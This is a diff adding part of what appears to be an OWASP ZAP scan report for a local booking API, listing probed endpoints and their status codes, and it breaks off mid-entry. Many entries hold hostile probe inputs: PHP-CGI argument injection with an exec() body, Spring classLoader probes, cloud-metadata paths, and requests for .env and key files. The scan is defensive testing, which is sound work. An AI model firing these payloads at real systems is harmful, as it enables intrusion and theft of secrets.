+							"uri": "http://host.docker.internal:3000/qr/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2698",
+							"uri": "http://host.docker.internal:3000/qr/.env",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/.env",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2684",
+							"uri": "http://host.docker.internal:3000/qr/.htaccess",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/.htaccess",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "16",
+							"uri": "http://host.docker.internal:3000/qr/3898266725363501634",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/3898266725363501634",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2671",
+							"uri": "http://host.docker.internal:3000/qr/trace.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/trace.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1525",
+							"uri": "http://host.docker.internal:3000/qr/verify?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify (class.module.classLoader.DefaultAssertio...)({token})",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2755",
+							"uri": "http://host.docker.internal:3000/server-info",
+							"nodeName": "http:\/\/host.docker.internal:3000\/server-info",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2724",
+							"uri": "http://host.docker.internal:3000/server-status",
+							"nodeName": "http:\/\/host.docker.internal:3000\/server-status",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2740",
+							"uri": "http://host.docker.internal:3000/server.key",
+							"nodeName": "http:\/\/host.docker.internal:3000\/server.key",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2726",
+							"uri": "http://host.docker.internal:3000/sftp-config.json",
+							"nodeName": "http:\/\/host.docker.internal:3000\/sftp-config.json",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2731",
+							"uri": "http://host.docker.internal:3000/sitemanager.xml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/sitemanager.xml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2751",
+							"uri": "http://host.docker.internal:3000/sites/default/files/.ht.sqlite",
+							"nodeName": "http:\/\/host.docker.internal:3000\/sites\/default\/files\/.ht.sqlite",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2738",
+							"uri": "http://host.docker.internal:3000/sites/default/private/files/backup_migrate/scheduled/test.txt",
+							"nodeName": "http:\/\/host.docker.internal:3000\/sites\/default\/private\/files\/backup_migrate\/scheduled\/test.txt",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "417",
+							"uri": "http://host.docker.internal:3000/spaces?-s",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces (-s)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1558",
+							"uri": "http://host.docker.internal:3000/spaces?aaa=bbb",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces (aaa)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1553",
+							"uri": "http://host.docker.internal:3000/spaces?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2705",
+							"uri": "http://host.docker.internal:3000/spaces/.env",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/.env",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2692",
+							"uri": "http://host.docker.internal:3000/spaces/.htaccess",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/.htaccess",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "17",
+							"uri": "http://host.docker.internal:3000/spaces/2289766516463179267",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/2289766516463179267",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "44",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1555",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2498",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2706",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/.env",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/.env",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2693",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/.htaccess",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/.htaccess",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "18",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/479105155284270146",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/479105155284270146",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "3",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/availability?date=date",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/availability (date)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2499",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/availability/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/availability\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2680",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/trace.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/trace.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2679",
+							"uri": "http://host.docker.internal:3000/spaces/trace.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/trace.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2759",
+							"uri": "http://host.docker.internal:3000/test.php",
+							"nodeName": "http:\/\/host.docker.internal:3000\/test.php",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2672",
+							"uri": "http://host.docker.internal:3000/trace.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/trace.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2749",
+							"uri": "http://host.docker.internal:3000/vb_test.php",
+							"nodeName": "http:\/\/host.docker.internal:3000\/vb_test.php",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2754",
+							"uri": "http://host.docker.internal:3000/vim_settings.xml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/vim_settings.xml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2733",
+							"uri": "http://host.docker.internal:3000/winscp.ini",
+							"nodeName": "http:\/\/host.docker.internal:3000\/winscp.ini",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2728",
+							"uri": "http://host.docker.internal:3000/ws_ftp.ini",
+							"nodeName": "http:\/\/host.docker.internal:3000\/ws_ftp.ini",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2707",
+							"uri": "http://host.docker.internal:3000/zap6590823207816640684",
+							"nodeName": "http:\/\/host.docker.internal:3000\/zap6590823207816640684",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1548",
+							"uri": "http://host.docker.internal:3000",
+							"nodeName": "http:\/\/host.docker.internal:3000 ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "434",
+							"uri": "http://host.docker.internal:3000/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/ (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "441",
+							"uri": "http://host.docker.internal:3000/?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/ (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1542",
+							"uri": "http://host.docker.internal:3000/auth",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "436",
+							"uri": "http://host.docker.internal:3000/auth?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "438",
+							"uri": "http://host.docker.internal:3000/auth?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1541",
+							"uri": "http://host.docker.internal:3000/auth/csrf",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/csrf ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "437",
+							"uri": "http://host.docker.internal:3000/auth/csrf?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/csrf (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "442",
+							"uri": "http://host.docker.internal:3000/auth/csrf?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/csrf (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1560",
+							"uri": "http://host.docker.internal:3000/auth/login",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login ()(------d55ffb77-725f-4acf-ae6e-056d18bf8bb9\r\nContent-Disposition: form-data; name=\"1\"\r\n\r\n{}\r\n------d55ffb77-725f-4acf-ae6e-056d18bf8bb9\r\nContent-Disposition: form-data; name=\"0\"\r\n\r\n[\"$1:a:a\"]\r\n------d55ffb77-725f-4acf-ae6e-056d18bf8bb9--\r\n)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1528",
+							"uri": "http://host.docker.internal:3000/auth/login",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login ()(aaa)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1523",
+							"uri": "http://host.docker.internal:3000/auth/login",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "24",
+							"uri": "http://host.docker.internal:3000/auth/login",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1",
+							"uri": "http://host.docker.internal:3000/auth/login",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "419",
+							"uri": "http://host.docker.internal:3000/auth/login?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "428",
+							"uri": "http://host.docker.internal:3000/auth/login?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2486",
+							"uri": "http://host.docker.internal:3000/auth/login/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login\/ ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "1543",
+							"uri": "http://host.docker.internal:3000/auth/me",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/me ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "439",
+							"uri": "http://host.docker.internal:3000/auth/me?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/me (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "448",
+							"uri": "http://host.docker.internal:3000/auth/me?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/me (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1531",
+							"uri": "http://host.docker.internal:3000/auth/refresh",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/refresh ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2",
+							"uri": "http://host.docker.internal:3000/auth/refresh",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/refresh ()({refreshToken})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "420",
+							"uri": "http://host.docker.internal:3000/auth/refresh?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/refresh (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "427",
+							"uri": "http://host.docker.internal:3000/auth/refresh?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/refresh (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2479",
+							"uri": "http://host.docker.internal:3000/auth/refresh/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/refresh\/ ()({refreshToken})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "0",
+							"uri": "http://host.docker.internal:3000/auth/register",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/register ()({email,password,name})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "161",
+							"uri": "http://host.docker.internal:3000/auth/register",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/register ()({email,password,name})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "409",
+							"otherinfo": ""
+						},
+						{
+							"id": "421",
+							"uri": "http://host.docker.internal:3000/auth/register?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/register (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "431",
+							"uri": "http://host.docker.internal:3000/auth/register?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/register (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2480",
+							"uri": "http://host.docker.internal:3000/auth/register/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/register\/ ()({email,password,name})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1527",
+							"uri": "http://host.docker.internal:3000/bookings",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "5",
+							"uri": "http://host.docker.internal:3000/bookings",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings ()({spaceId,startsAt,endsAt})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "73",
+							"uri": "http://host.docker.internal:3000/bookings",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings ()({spaceId,startsAt,endsAt})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "423",
+							"uri": "http://host.docker.internal:3000/bookings?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "429",
+							"uri": "http://host.docker.internal:3000/bookings?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "2482",
+							"uri": "http://host.docker.internal:3000/bookings/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/ ()({spaceId,startsAt,endsAt})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "1545",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "443",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "449",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "7",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/payment",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/payment",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1530",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/payment",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/payment ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "422",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/payment?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/payment (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "430",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/payment?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/payment (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2481",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/payment/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/payment\/",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1544",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/qr",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/qr ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "445",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/qr?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/qr (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "453",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/qr?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/qr (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1952",
+							"uri": "http://host.docker.internal:3000/computeMetadata/v1/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/computeMetadata\/v1\/ ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1540",
+							"uri": "http://host.docker.internal:3000/health",
+							"nodeName": "http:\/\/host.docker.internal:3000\/health ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "447",
+							"uri": "http://host.docker.internal:3000/health?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/health (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "455",
+							"uri": "http://host.docker.internal:3000/health?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/health (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1949",
+							"uri": "http://host.docker.internal:3000/latest/meta-data/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/latest\/meta-data\/ ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1962",
+							"uri": "http://host.docker.internal:3000/metadata/instance",
+							"nodeName": "http:\/\/host.docker.internal:3000\/metadata\/instance ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1968",
+							"uri": "http://host.docker.internal:3000/metadata/v1",
+							"nodeName": "http:\/\/host.docker.internal:3000\/metadata\/v1 ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1550",
+							"uri": "http://host.docker.internal:3000/metrics",
+							"nodeName": "http:\/\/host.docker.internal:3000\/metrics ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "446",
+							"uri": "http://host.docker.internal:3000/metrics?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
